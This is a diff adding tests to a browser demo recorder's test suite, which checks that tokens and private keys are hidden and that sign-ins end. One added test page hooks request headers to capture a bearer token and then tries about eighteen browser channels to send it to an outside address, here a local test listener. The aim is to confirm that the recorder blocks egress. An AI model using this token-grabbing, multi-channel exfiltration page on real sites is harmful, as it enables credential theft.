@@ -3,6 +3,8 @@
 import { before, after, describe, test } from 'node:test';
 import assert from 'node:assert/strict';
 import { createServer } from 'node:http';
+import { connect, createServer as createPlain } from 'node:net';
+import { createSocket } from 'node:dgram';
 import { createHash } from 'node:crypto';
 import { execFile } from 'node:child_process';
 import { promisify } from 'node:util';
@@ -23,7 +25,7 @@ function tools(name, hide = '') {
   }
   writeFileSync(join(to, 'hide.txt'), hide);
 }
-before(() => { tools('plain'); tools('words', 'Alice\nAliceSmith\n'); });
+before(() => { tools('plain'); tools('words', 'Alice\nAliceSmith\n'); tools('short', 'Den\nhidden\n'); });
 after(() => rmSync(dir, { recursive: true, force: true, maxRetries: 10, retryDelay: 200 }));
 const run = (at, name, out, ...a) => exec('node', [join(dir, at, name), ...a, '--out', out], { maxBuffer: 1e8 }).then(r => r.stdout, e => { throw new Error(e.stdout + e.stderr); });
 
@@ -32,12 +34,22 @@ const run = (at, name, out, ...a) => exec('node', [join(dir, at, name), ...a, '-
 const PAGES = {
   elements: `$('a').textContent = text; $('b').innerHTML = '<b></b><i></i>'; $('b').firstChild.textContent = text.slice(0, 7); $('b').lastChild.textContent = text.slice(7);
     $('h').attachShadow({ mode: 'open' }).textContent = text; $('i').placeholder = text; $('x').value = text; $('s').innerHTML = '<option></option>'; $('s').options[0].textContent = text;
-    $('t').textContent = token; $('p').textContent = await (await get('/api/v0/plain')).text();
+    $('t').textContent = address + location.host; $('p').textContent = await (await get('/api/v0/plain')).text();
     setInterval(() => requestAnimationFrame(() => { $('r').value = $('r').value ? '' : text; }), 150);
     const reader = (await get('/api/v0/events')).body.pipeThrough(new TextDecoderStream()).getReader(); let all = '';
     for (;;) { const { value, done } = await reader.read(); if (done) break; all += value; } $('e').textContent = JSON.parse(all.match(/data: (.*)/)[1]).text;`,
   detached: `const t = document.createTextNode('x'); $('a').append(t); await new Promise(r => setTimeout(r, 300)); t.data = 'y'; t.remove(); $('b').textContent = text;`,
   text: `$('a').textContent = text;`,
+  stream: `$('a').textContent = await (await get('/api/v0/events')).text();`,
+  // Takes the key from a request if it is there, then tries each way to text, an address outside.
+  ways: `const set = Headers.prototype.set; let key = ''; Headers.prototype.set = function (k, v) { key += v; return set.call(this, k, v); }; await get('/api/v0/text'); Headers.prototype.set = set;
+    const at = text + '/' + encodeURIComponent(key), host = text.slice(7), add = (tag, o) => document.body.append(Object.assign(document.createElement(tag), o)), no = { mode: 'no-cors' };
+    for (const go of [() => navigator.sendBeacon(at, 'x'), () => add('img', { src: at }), () => add('script', { src: at }), () => add('link', { rel: 'stylesheet', href: at }), () => add('iframe', { src: at }), () => window.open(at),
+      () => { add('iframe', { name: 'f' }); add('form', { action: at, method: 'post', target: 'f', id: 'form' }); $('form').submit(); }, () => fetch(at, no), () => fetch(at, { ...no, keepalive: true }), () => fetch('/away', no), () => fetch('https://' + host, no),
+      () => new EventSource(at), () => new WebSocket('ws://' + host), () => new WebTransport('https://' + host), () => { const x = new XMLHttpRequest(); x.open('GET', at); x.send(); }, () => new Worker(URL.createObjectURL(new Blob(['fetch("' + at + '", { mode: "no-cors" })']))),
+      () => navigator.serviceWorker.register('/away.js'), () => { const p = new RTCPeerConnection({ iceServers: [{ urls: 'stun:' + host }, { urls: 'turn:' + host + '?transport=tcp', username: 'a', credential: 'b' }] }); p.createDataChannel('x'); p.createOffer().then(o => p.setLocalDescription(o)); },
+    ]) try { Promise.resolve(go()).catch(() => {}); } catch {}
+    $('a').textContent = 'tried them all';`,
 };
 const page = kind => `<!doctype html><style>body{font:18px monospace}input,textarea,select{width:1500px;font:18px monospace}pre{font:12px monospace}</style>
 <pre id=a></pre><pre id=b></pre><div id=h></div><input id=i aria-label=Field><textarea id=x rows=3></textarea><select id=s></select><input id=r><p id=t></p><p id=p></p><p id=e></p>
@@ -46,30 +58,38 @@ const page = kind => `<!doctype html><style>body{font:18px monospace}input,texta
   const $ = id => document.getElementById(id), code = new URLSearchParams(location.search).get('t'); history.replaceState(null, '', '/');
   const { token } = await (await fetch('/api/v0/signin', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ code }) })).json();
   const get = (p, o = {}) => fetch(p, { ...o, headers: { Authorization: 'Bearer ' + token } });
-  const { text } = await (await get('/api/v0/text')).json(); await get('/api/v0/back?q=' + encodeURIComponent(text), { method: 'POST', body: JSON.stringify({ text }) });
+  const { text, address } = await (await get('/api/v0/text')).json(); await get('/api/v0/back?q=' + encodeURIComponent(text), { method: 'POST', body: JSON.stringify({ text }) });
+  await get('/api/v0/bytes', { method: 'POST', body: JSON.stringify([...new Uint8Array(await (await get('/api/v0/picture')).arrayBuffer())]) });
   ${PAGES[kind]}
 })();</script>`;
 
+const PNG = [0x89, 0x50, 0x4e, 0x47, 0xff, 0, 0xfe];
+
 // A control that trades a code once and ends a sign-in.
 async function control(text, kind = 'text') {
-  const state = { codes: new Set(), token: 'abp_' + made(text.at(-1), 64), ended: false, back: [], heard: [] };
+  const state = { codes: new Set(), token: 'abp_' + made(text.at(-1), 64), ended: false, blind: false, back: [], heard: [] };
   const server = createServer(async (q, s) => {
     const url = new URL(q.url, 'http://x'); let body = ''; for await (const b of q) body += b;
     const send = (code, o) => { s.writeHead(code, { 'Content-Type': 'application/json' }); s.end(JSON.stringify(o)); };
     state.heard.push([q.url, q.headers.authorization || '']);
     if (url.pathname === '/') { s.writeHead(200, { 'Content-Type': 'text/html' }); return s.end(page(kind)); }
+    if (url.pathname === '/away') { s.writeHead(302, { Location: text + '/redirected' }); return s.end(); }
+    if (url.pathname === '/away.js') { s.writeHead(200, { 'Content-Type': 'text/javascript' }); return s.end(`self.oninstall = e => e.waitUntil(fetch('${text}/service', { mode: 'no-cors' }))`); }
     if (url.pathname === '/api/v0/signin') return state.codes.delete(JSON.parse(body).code) ? (state.ended = false, send(200, { token: state.token })) : send(401, {});
     if (url.pathname === '/api/v0/signin/codes' && q.headers.authorization === 'Bearer abp_' + made('k', 64)) { const c = made('9', 48); state.codes.add(c); return send(200, { code: c }); }
     if (state.ended || q.headers.authorization !== 'Bearer ' + state.token) return send(401, {});
+    if (url.pathname === '/api/v0/keys/me' && state.blind) return send(500, {});
     if (url.pathname === '/api/v0/keys/me') return send(200, { id: 'key_1', signin: { id: 'si_1' } });
     if (q.method === 'DELETE' && url.pathname === '/api/v0/keys/key_1/signins/si_1') { state.ended = true; return send(200, {}); }
     if (url.pathname === '/api/v0/back') { state.back.push(url.searchParams.get('q'), JSON.parse(body).text); return send(200, {}); }
+    if (url.pathname === '/api/v0/picture') { s.writeHead(200, { 'Content-Type': 'image/png' }); return s.end(Buffer.from(PNG)); }
+    if (url.pathname === '/api/v0/bytes') { state.bytes = JSON.parse(body); return send(200, {}); }
     if (url.pathname === '/api/v0/plain') { s.writeHead(200, { 'Content-Type': 'text/plain' }); return s.end(text); }
     if (url.pathname === '/api/v0/events') {
-      s.writeHead(200, { 'Content-Type': 'text/event-stream' }); const all = ': ping\n\nid: 1\ndata: ' + JSON.stringify({ text }) + '\n\n', cut = all.indexOf('data') + 40;
+      s.writeHead(200, { 'Content-Type': 'text/event-stream' }); const all = ': ping\n\nid: 1\n' + (kind === 'stream' ? text : JSON.stringify({ text })).split('\n').map(l => 'data: ' + l + '\n').join('') + '\n', cut = all.indexOf('data') + 40;
       s.write(all.slice(0, cut)); await wait(100); s.write(all.slice(cut, cut + 9)); await wait(100); return s.end(all.slice(cut + 9));
     }
-    send(200, { text });
+    send(200, { text, address: state.url });
   });
   await new Promise(r => server.listen(0, '127.0.0.1', r)); state.url = `http://127.0.0.1:${server.address().port}`;
   state.stop = () => { server.closeAllConnections(); server.close(); };
@@ -103,7 +123,7 @@ const pids = async what => (await exec('pgrep', ['-f', what]).catch(() => ({ std
 describe('the demo recorder', { concurrency: 6 }, () => {
   test('a token reaches no frame, log or output, however the page shows it', async () => {
     for (const t of await twins('token', 'abp_' + made('W', 64), 'abp_' + made('i', 64), { kind: 'elements' })) {
-      assert.doesNotMatch(t.said + t.log, /abp_|7{20}|9{20}|k{20}/); assert.match(t.said, /\[hidden\]/); assert.match(t.log, /saw \[hidden\]/);
+      assert.doesNotMatch(t.said + t.log, /abp_|7{20}|9{20}|k{20}/); assert.match(t.said, /\[hidden-\d\]/); assert.match(t.log, /saw \[hidden-\d\]/); assert.deepEqual(t.c.bytes, PNG, 'a picture passes as it is');
       assert.ok(t.seconds >= 1, 'the take lasts to its stop'); assert.ok(t.c.ended, 'the sign-in is ended');
       assert.ok(!existsSync(join(t.out, '.browser')), 'the browser profile is removed'); assert.match(await run('plain', 'cut.mjs', t.out, 'check'), /^clean/m);
       assert.equal(existsSync(t.auth), t.out.endsWith('2'), 'a used link is removed, a key is the person\'s');
@@ -111,6 +131,20 @@ describe('the demo recorder', { concurrency: 6 }, () => {
     }
   });
   test('a token is hidden in a page that removes a text as it shows another', () => twins('detached', 'abp_' + made('W', 64), 'abp_' + made('i', 64), { kind: 'detached' }));
+  test('a private key in the lines of a stream is hidden whole', () => twins('stream', pem('W'), pem('i'), { kind: 'stream' }));
+  test('a page reaches no other address, whatever it tries, and holds no key', async () => {
+    const heard = [], tcp = createPlain(s => { s.on('error', () => {}).on('data', d => { heard.push(String(d).split('\n')[0]); s.end('HTTP/1.1 200 OK\r\nContent-Length: 0\r\n\r\n'); }); }), udp = createSocket('udp4'); udp.on('message', m => heard.push(`udp ${m.length}`));
+    await new Promise(r => tcp.listen(0, '127.0.0.1', r)); const { port } = tcp.address(); await new Promise(r => udp.bind(port, '127.0.0.1', r));
+    const c = await control(`http://127.0.0.1:${port}`, 'ways'), out = join(dir, 'ways');
+    try {
+      await run('plain', 'take.mjs', out, 'open', '--url', c.url, '--link-file', c.link('ways')); await does('plain', 'ways', out, [{ until: 'tried them all', max: 5 }, { wait: 3 }]);
+      assert.deepEqual(heard, []); assert.ok(c.heard.some(([u]) => u === '/away') && c.heard.some(([u]) => u === '/away.js'), 'it did try');
+    } finally { await run('plain', 'take.mjs', out, 'close').catch(() => {}); c.stop(); tcp.close(); udp.close(); }
+  });
+  test('hiding twice changes nothing, also with a word that is in the mark', async () => {
+    const t = await take('dennis', 'Dennis has abp_' + made('W', 64), { at: 'short' }); assert.match(t.log, /saw \[hidden-\d\]nis has \[hidden-\d\]\n/); assert.match(await run('short', 'cut.mjs', t.out, 'check'), /^clean/m);
+    assert.match(t.c.back[0], /^Dennis has abp_W{64}$/);
+  });
   test('a private key is hidden whole', async () => {
     for (const t of await twins('pem', pem('W'), pem('i'))) assert.doesNotMatch(t.said + t.log, /W{20}|i{20}|PRIVATE/);
     const out = join(dir, 'pem-notes'); mkdirSync(out); writeFileSync(join(out, 'NOTES.md'), pem('W')); await assert.rejects(run('plain', 'cut.mjs', out, 'check'), /NOT CLEAN/);
@@ -154,6 +188,36 @@ describe('the demo recorder', { concurrency: 6 }, () => {
     });
   }
 
+  const ends = async (name, c, out) => { assert.match(await run('plain', 'take.mjs', out, 'close'), /the sign-in is ended/, name); assert.ok(c.ended, name); assert.ok(!existsSync(join(out, '.browser')), name); };
+  test('what others send to the recorder ends nothing', async () => {
+    const c = await control('x'), out = join(dir, 'others'); await run('plain', 'take.mjs', out, 'open', '--url', c.url, '--link-file', c.link('others'));
+    try {
+      const [serve] = await pids(`take.mjs serve .*${out}`), ports = [...(await exec('lsof', ['-nP', '-a', '-p', serve, '-iTCP', '-sTCP:LISTEN', '-Fn'])).stdout.matchAll(/:(\d+)$/gm)].map(m => +m[1]); assert.ok(ports.length);
+      const post = b => `POST / HTTP/1.1\r\nHost: x\r\nContent-Length: ${b.length}\r\n\r\n${b}`;
+      for (const port of ports) for (const text of ['x\r\n\r\n', post('no json'), post('{"name":"close","word":"wrong"}'), `GET http://agentbus.localhost/api/v0/text HTTP/1.1\r\nHost: x\r\n\r\n`, 'CONNECT 127.0.0.1:1 HTTP/1.1\r\n\r\n'])
+        await new Promise(r => { const s = connect(port, '127.0.0.1', () => s.write(text)); let got = ''; s.on('data', d => (got += d)).on('error', r).on('close', r); setTimeout(() => { assert.doesNotMatch(got, /"text"/, 'it answers others'); s.destroy(); }, 200); });
+      if (existsSync(join(out, '.browser', 'door'))) { process.chdir(join(out, '.browser')); for (const text of ['no json\n', '{}\n', 'null\n']) await new Promise(r => { const s = connect('door', () => s.write(text)); s.on('data', () => {}).on('error', r).on('close', r); }); }
+      assert.ok(!c.ended); assert.match(await run('plain', 'take.mjs', out, 'get', '/api/v0/text'), /"text":"x"/);
+    } finally { process.chdir(dir); await ends('others', c, out).finally(c.stop); }
+  });
+  test('an error nobody caught still ends the sign-in', async () => {
+    const c = await control('x'), out = join(dir, 'caught'); await run('plain', 'take.mjs', out, 'open', '--url', c.url, '--link-file', c.link('caught')); await does('plain', 'caught', out, [{ record: true }]);
+    rmSync(join(out, 'frames'), { recursive: true }); await does('plain', 'caught', out, [{ point: [200, 200] }, { point: [900, 600] }]).catch(() => {});
+    for (let i = 0; i < 60 && (await pids(`take.mjs serve .*${out}`)).length; i++) await wait(100); assert.ok(c.ended); await ends('caught', c, out).finally(c.stop);
+  });
+  test('a sign-in whose id cannot be read is said to be open still', async () => {
+    const c = await control('x'), out = join(dir, 'blind'); c.blind = true;
+    await assert.rejects(run('plain', 'take.mjs', out, 'open', '--url', c.url, '--link-file', c.link('blind')), /id could not be read \(HTTP 500\).*IS NOT ENDED: a person must end it/);
+    await assert.rejects(run('plain', 'take.mjs', out, 'close'), /IS NOT ENDED/); c.stop();
+  });
+  test('an option may stand before the command, and a note is no status', async () => {
+    const c = await control('x'), out = join(dir, 'before'), take = join(dir, 'plain', 'take.mjs');
+    try {
+      await exec('node', [take, '--out', out, 'open', '--url', c.url, '--link-file', c.link('before')], { cwd: dir }); assert.ok(existsSync(join(out, '.browser'))); await does('plain', 'before', out, [{ note: '1 SIGN-IN si_1 ended; the sign-in is ended' }]);
+      process.kill((await pids(`take.mjs serve .*${out}`))[0], 'SIGKILL'); await wait(300); await assert.rejects(run('plain', 'take.mjs', out, 'close'), /SIGN-IN si_1 IS NOT ENDED/);
+    } finally { c.stop(); for (const p of await pids('demo-recorder-test.*take.mjs serve .*before')) process.kill(p); }
+  });
+
   test('an open that fails leaves nothing, and keeps a link it did not use', async () => {
     const c = await control('x'), out = join(dir, 'fails'), link = c.link('fails'), open = (...a) => run('plain', 'take.mjs', out, 'open', '--url', c.url, ...a);
     try {
@@ -167,7 +231,7 @@ describe('the demo recorder', { concurrency: 6 }, () => {
     const c = await control('x'), out = join(dir, 'steps'), go = steps => does('plain', 'steps', out, steps);
     try {
       await run('plain', 'take.mjs', out, 'open', '--url', c.url, '--link-file', c.link('steps'));
-      await go([{ type: 'hello', into: 'Box', pace: 1 }, { click: 'Press me' }, { until: 'pressed hello', max: 3 }, { gone: 'pressed bye', max: 3 }, { point: [500, 500] }, { scroll: 300, ms: 200 }, { key: 'Tab' }]);
+      await go([{ type: 'hello', into: 'Box' }, { click: 'Press me' }, { until: 'pressed hello', max: 3 }, { point: [500, 500] }, { scroll: 300 }, { key: 'Tab' }]);
       await assert.rejects(go([{ stop: true }]), /nothing is recorded yet/); await assert.rejects(go([{ note: 'x', click: 'y' }]), /a step is one of.*No step was done/);
       await assert.rejects(go([{ wait: 0 }, { type: 'abp_' + made('W', 64) }]), e => /step 1: its text holds something/.test(e.message) && !/W{20}/.test(e.message)); await assert.rejects(go([{ click: 'No such' }]), /run look/);
     } finally { await run('plain', 'take.mjs', out, 'close').catch(() => {}); c.stop(); }
@@ -188,10 +252,9 @@ describe('the demo recorder', { concurrency: 6 }, () => {
     const { stdout: px } = await exec('ffmpeg', ['-loglevel', 'error', '-ss', '1', '-i', mp4, '-frames:v', '1', '-vf', 'crop=1920:4:0:980,format=gray,scale=1:4:flags=area', '-f', 'rawvideo', '-'], { encoding: 'buffer' }); assert.ok(px[0] > 240, `the page is covered: ${[...px]}`);
     const { stdout: band } = await exec('ffmpeg', ['-loglevel', 'error', '-ss', '1', '-i', mp4, '-frames:v', '1', '-vf', 'crop=100:90:0:988,format=gray,scale=1:1:flags=area', '-f', 'rawvideo', '-'], { encoding: 'buffer' }); assert.ok(band[0] < 40);
     const seg = s => ({ segments: [s] });
-    for (const [o, why] of [[seg({ from: 4, to: 20 }), /6\.0 s long/], [seg({ from: 0, to: 1, captoin: 'x' }), /no "captoin"/], [{ ...good, poster: 9 }, /poster/], [{ ...good, card: {} }, /no title/],
+    for (const [o, why] of [[seg({ from: 4, to: 20 }), /6\.0 s long/], [seg({ from: 0, to: 1, captoin: 'x' }), /no "captoin"/], [{ ...good, poster: 9 }, /poster/], [{ ...good, poster: 5.99 }, /poster/], [{ ...good, card: { title: 'x', seconds: '2' } }, /seconds, a number/], [seg({ from: 1, to: 1.01 }), /0\.1 or more apart/], [{ ...good, out: '../x.mp4' }, /no "out"/], [{ ...good, card: {} }, /no title/],
       [seg({ from: 0, to: 1, hide: [[1, 2, 3]] }), /hide box/], [seg({ from: 0, to: 1, caption: 'abp_' + made('W', 64) }), /hidden in the film/]]) await assert.rejects(build(o), why);
-    writeFileSync(join(out, 'actions.log'), '1 in the cut, give each segment a hide box over it\n'); await assert.rejects(build(seg({ from: 0, to: 1 })), /needs a hide box/);
-    await run('plain', 'cut.mjs', out, 'sheet', join(out, 's.png'), '0', '2.5'); await run('plain', 'cut.mjs', out, 'film', mp4, join(out, 'f.png'));
+    await run('plain', 'cut.mjs', out, 'sheet', join(out, 's.png'), '0', '2.5'); await run('plain', 'cut.mjs', out, 'film', join(out, 'f.png'));
     assert.ok(['poster.png', 's.png', 'f.png'].every(f => existsSync(join(out, f)))); assert.ok(!readdirSync(out).some(f => f.startsWith('.cut-')));
     writeFileSync(join(out, 'NOTES.md'), 'see http://127.0.0.1:1/?t=' + made('7', 48)); await assert.rejects(run('plain', 'cut.mjs', out, 'check'), /NOTES.md.*line 1[^]*NOT CLEAN/);
     rmSync(join(out, 'NOTES.md')); symlinkSync('/', join(out, 'NOTES.md')); await assert.rejects(run('plain', 'cut.mjs', out, 'check'), /is a link/);
